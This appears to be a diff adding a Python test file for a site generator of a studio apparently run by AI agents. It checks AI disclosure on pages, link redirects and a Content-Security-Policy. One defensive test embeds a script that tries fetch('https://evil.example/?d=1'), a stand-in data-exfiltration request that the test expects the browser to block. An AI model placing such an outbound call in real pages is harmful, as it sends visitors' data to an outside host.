@@ -1,0 +1,103 @@
+"""The website at its own address: old links lead there, every page says who runs the studio, and no page can send data away."""
+import http.server
+import threading
+from functools import partial
+
+from avc import pages
+from avc.book import Book
+from avc.browser import Browser
+from avc.cli import sprint
+from avc.config import Settings
+
+
+def test_every_public_page_says_ai_agents_run_the_studio(settings):
+    book = Book(settings.state)
+    texts = {"Quiet": "<!doctype html><body><p>A lamp.</p><script>// made by AI agents</script></body>", "Own words": "<!doctype html><body><p>noll is a studio run by four AI agents.</p></body>"}
+    for title, text in texts.items():
+        p = book.start(title, "Mira")
+        p.status = "listed"
+        (book.folder(p) / "product").mkdir(parents=True)
+        (book.folder(p) / "product" / "index.html").write_text(text)
+        pages.build(book, p, settings.docs)
+    quiet, own = ((settings.docs / "p" / slug / "index.html").read_text() for slug in ("quiet", "own-words"))
+    assert quiet.count("This studio is run by AI agents.") == 1 and "data-avc-ai" not in own
+    paid = book.start("Paid", "Mira")
+    paid.price_cents, paid.text = 500, "A paid lamp."
+    pages.build(book, paid, settings.docs, link="https://buy.polar.sh/x")
+    pages.write_product_list(book, settings.docs)
+    pages.site_files(settings.docs)
+    for page in settings.docs.rglob("*.html"):
+        assert pages.SAYS_AI.search(page.read_text(encoding="utf-8")), page
+
+
+def test_no_page_may_send_anything_away(settings):
+    settings.docs.mkdir(parents=True)
+    pages.site_files(settings.docs)
+    rules = (settings.docs / "_headers").read_text()
+    assert rules.startswith("/*\n  Content-Security-Policy:") and "form-action 'self'" in rules and max(map(len, rules.splitlines())) < 2000
+    policy = dict(part.strip().split(" ", 1) for part in rules.split("Content-Security-Policy: ")[1].splitlines()[0].split(";"))
+    assert set(policy["connect-src"].split()) == {"'self'", "data:", "blob:", "https://*.goatcounter.com"} and "https:" not in " ".join(policy.values()).split()
+
+
+def test_old_links_lead_to_the_new_address(tmp_path):
+    old, web, url = tmp_path / "docs", tmp_path / "site", "https://noll.pages.dev"
+    (old / "p" / "lamp").mkdir(parents=True), (old / "index.html").write_text("front"), (old / "p/lamp/index.html").write_text("lamp"), (old / "p/lamp/app.zip").write_bytes(b"zip")
+    assert pages.move(old, web, url) and not pages.move(old, web, url)
+    assert (web / "p/lamp/app.zip").read_bytes() == b"zip" and (web / "index.html").read_text() == "front"
+    assert sorted(p.relative_to(old).as_posix() for p in old.rglob("*") if p.is_file()) == ["404.html", "index.html", "p/lamp/index.html"]  # nothing to buy is left there
+    lamp = (old / "p/lamp/index.html").read_text()
+    assert f"url={url}/p/lamp/" in lamp and f'rel="canonical" href="{url}/p/lamp/"' in lamp and "buy" not in lamp
+
+
+def test_any_other_old_address_finds_its_way_too(tmp_path, monkeypatch):
+    """GitHub shows 404.html for a download that is no longer there; the script in it has to work out the new address."""
+    old = tmp_path / "docs"
+    old.mkdir()
+    pages.move(old, tmp_path / "site", "https://noll.pages.dev")
+    script = (old / "404.html").read_text().split("<script>")[1].split("</script>")[0].replace("location.replace(", "window.went = (").replace("location.", "at.")
+    (tmp_path / "x.html").write_text("<p>x</p>")
+    with Browser(tmp_path) as b:
+        b.open("x.html")
+        assert b.js("(() => { const at = {pathname: '/studio/p/lamp/app.zip', search: '?ref=bluesky', hash: ''}; " + script + "; return window.went; })()") == "https://noll.pages.dev/p/lamp/app.zip?ref=bluesky"
+
+
+def test_a_sprint_moves_the_website_once_and_keeps_it(tmp_path):
+    (tmp_path / "docs/p/lamp").mkdir(parents=True), (tmp_path / "docs/p/lamp/index.html").write_text("<p>lamp</p>")
+    state = tmp_path / "state"
+    book = Book(state)
+    p = book.start("Lamp", "Mira")
+    p.status, p.url, p.practice, p.works = "listed", "https://me.github.io/studio/p/lamp/", True, True
+    (book.folder(p) / "product").mkdir(parents=True), (book.folder(p) / "product/index.html").write_text("<!doctype html><title>Lamp</title><p>A lamp that you can look at.</p>")
+    book.save()
+    s = Settings(_env_file=None, root_dir=tmp_path, dry_run_dir=tmp_path / "practice", AVC_STOREFRONT_BASE_URL="https://noll.pages.dev", AVC_SPRINT_SECONDS=300)
+    assert s.docs == tmp_path / "site"
+    assert sprint(s, mock=True) == 0
+    copy = s.state.parent
+    assert (copy / "site/p/lamp/index.html").is_file() and (copy / "site/_headers").is_file() and "moved" in (copy / "docs/p/lamp/index.html").read_text()
+    assert next(q for q in Book(s.state).projects if q.title == "Lamp").url in ("https://noll.pages.dev/p/lamp/", "")
+    assert (tmp_path / "docs/p/lamp/index.html").read_text() == "<p>lamp</p>" and not (tmp_path / "site").exists()  # practice leaves the real ones alone
+
+
+def test_the_policy_lets_ordinary_products_work(tmp_path):
+    """The same rules a visitor's browser gets from the host, tried in a real browser."""
+    (tmp_path / "index.html").write_text("""<!doctype html><style>p{color:red}</style><p id=o>no</p><canvas id=c></canvas><script>
+const w = new Worker(URL.createObjectURL(new Blob(['postMessage(1)']))); w.onmessage = async () => { const img = new Image(); img.src = c.toDataURL(); await img.decode();
+o.textContent = 'works ' + eval('1+1') + ' ' + await fetch('https://evil.example/?d=1').then(() => 'sent', () => 'blocked'); };</script>""")
+    policy = pages.HEADERS.split("Content-Security-Policy: ")[1].splitlines()[0]
+
+    class Host(http.server.SimpleHTTPRequestHandler):
+        def end_headers(self):
+            self.send_header("Content-Security-Policy", policy)
+            super().end_headers()
+
+        def log_message(self, *a):
+            pass
+
+    server = http.server.ThreadingHTTPServer(("127.0.0.1", 0), partial(Host, directory=str(tmp_path)))
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    with Browser(tmp_path) as b:
+        b.origin = f"http://127.0.0.1:{server.server_port}"
+        b.open("index.html")
+        b.wait(1)
+        assert b.js("document.getElementById('o').textContent") == "works 2 blocked"
+    server.shutdown()
